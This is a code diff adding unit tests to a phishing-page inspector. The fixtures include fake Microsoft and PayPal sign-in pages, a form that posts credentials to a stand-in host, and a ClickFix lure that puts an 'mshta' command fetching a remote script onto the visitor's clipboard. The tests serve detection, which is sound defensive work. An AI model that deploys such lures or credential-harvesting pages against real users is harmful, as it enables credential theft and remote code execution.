@@ -112,6 +112,83 @@ public sealed class PhishingInspectorTests
         Assert.Contains("scheme", result.BlockedReason);
     }
 
+    [Theory]
+    [InlineData("<title>Sign in to your account</title><p>Microsoft</p><input type=password>", ThreatVerdict.Malicious, "copies Microsoft's sign-in page")]
+    [InlineData("<title>Portal</title><img src='https://aadcdn.msauth.net/logo.svg'><INPUT TYPE = 'Password'>", ThreatVerdict.Malicious, "copies Microsoft's sign-in page")]
+    [InlineData("<title>PayPal: Log in</title><input type=\"password\">", ThreatVerdict.Suspicious, "names 'paypal' in its title")]
+    [InlineData("<title>PayPal: Log in</title><form action='https://collect.example.net/x'><input type=\"password\">", ThreatVerdict.Malicious, "another site, 'collect.example.net'")]
+    [InlineData("<p>Verify you are human: press <b>Windows</b> + R, then Ctrl+V</p><script>navigator.clipboard.writeText('mshta https://x.example/a')</script>", ThreatVerdict.Malicious, "ClickFix")]
+    // Ordinary pages
+    [InlineData("<title>Intranet</title><form action='/session'><input type=password>", ThreatVerdict.Benign, "The page asks for a password.")]
+    [InlineData("<title>Microsoft results beat expectations</title><p>News</p>", ThreatVerdict.Benign, "The page is titled")]
+    [InlineData("<title>Excel tips from Microsoft fans</title><input type=password>", ThreatVerdict.Benign, "names 'microsoft' in its title")]
+    [InlineData("<title>Docs</title><p>Run <code>powershell Get-Date</code></p><script>navigator.clipboard.writeText(code)</script>", ThreatVerdict.Benign, "The page is titled")]
+    public async Task Page_IsJudgedByWhatItDoesToItsVisitor(string html, ThreatVerdict expected, string finding)
+    {
+        // A hacked site, whose address gives nothing away
+        var result = await InspectAsync("https://gardening-club.example.org/spring/", _ => Html(html));
+
+        Assert.True(result.Verdict == expected, Describe(result));
+        Assert.Contains(result.Findings, f => f.Contains(finding));
+        Assert.Equal(finding == "ClickFix", AttackTechniqueMapper.Map([result], []).Any(t => t.Id == "T1204.004"));
+    }
+
+    [Fact]
+    public async Task GenuineSignInPages_AreBenign()
+    {
+        const string page = "<title>Sign in to your account</title><img src='https://aadcdn.msauth.net/x.svg'><form action='https://login.live.com/'><input type=password>";
+
+        Assert.Equal(ThreatVerdict.Benign, (await InspectAsync("https://login.microsoftonline.com/common", _ => Html(page))).Verdict);
+        Assert.Equal(ThreatVerdict.Benign, (await InspectAsync("https://www.paypal.com/home", _ => Html("<title>Log in to your PayPal account</title><input type=password>"))).Verdict);
+    }
+
+    [Fact]
+    public async Task RedirectWrittenIntoThePage_IsFollowedButAReloadIsNot()
+    {
+        var result = await InspectAsync("https://start.example.org/", request => Html(request.RequestUri!.Host == "start.example.org"
+            ? "<meta http-equiv='Refresh' content=\"0; URL='https://harvest.example.net/in'\">"
+            : "<meta http-equiv=refresh content='5; url=https://harvest.example.net/in'><title>PayPal login</title><input type=password>"));
+
+        Assert.Equal(["https://start.example.org/", "https://harvest.example.net/in"], result.RedirectChain);
+        Assert.Equal(ThreatVerdict.Malicious, result.Verdict);
+        Assert.DoesNotContain(result.Findings, f => f.Contains("loop"));
+    }
+
+    [Fact]
+    public async Task HugeBrokenOrBinaryPages_AreReadWithinLimits()
+    {
+        var huge = await InspectAsync("https://a.example.org/", _ => new HttpResponseMessage { Content = new StreamContent(new EndlessPage(failAfter: null)) });
+        var broken = await InspectAsync("https://a.example.org/", _ => new HttpResponseMessage { Content = new StreamContent(new EndlessPage(failAfter: 5000)) });
+        var binary = await InspectAsync("https://a.example.org/", _ => new HttpResponseMessage { Content = new ByteArrayContent([0, 1, 2]) { Headers = { ContentType = new("application/pdf") } } });
+
+        Assert.All([huge, broken], r => Assert.Contains(r.Findings, f => f.Contains("asks for a password")));
+        Assert.Empty(binary.Findings);
+        Assert.All([huge, broken, binary], r => Assert.Equal(200, r.HttpStatusCode));
+    }
+
+    private static HttpResponseMessage Html(string html) =>
+        new() { Content = new StringContent(html, System.Text.Encoding.UTF8, "text/html") };
+
+    /// <summary>A password field followed by text that never ends, or that breaks off.</summary>
+    private sealed class EndlessPage(int? failAfter) : MemoryStream
+    {
+        private int _sent;
+
+        public override ValueTask<int> ReadAsync(Memory<byte> buffer, CancellationToken cancellationToken = default)
+        {
+            if (_sent > failAfter)
+            {
+                throw new IOException("connection reset");
+            }
+
+            buffer.Span.Fill((byte)'x');
+            "<input type=password>"u8.CopyTo(_sent == 0 ? buffer.Span : new byte[32]);
+            var count = Math.Min(buffer.Length, 4096);
+            _sent += count;
+            return ValueTask.FromResult(count);
+        }
+    }
+
     [Fact]
     public async Task SiteThatNeverAnswers_IsNotCalledBenign()
     {
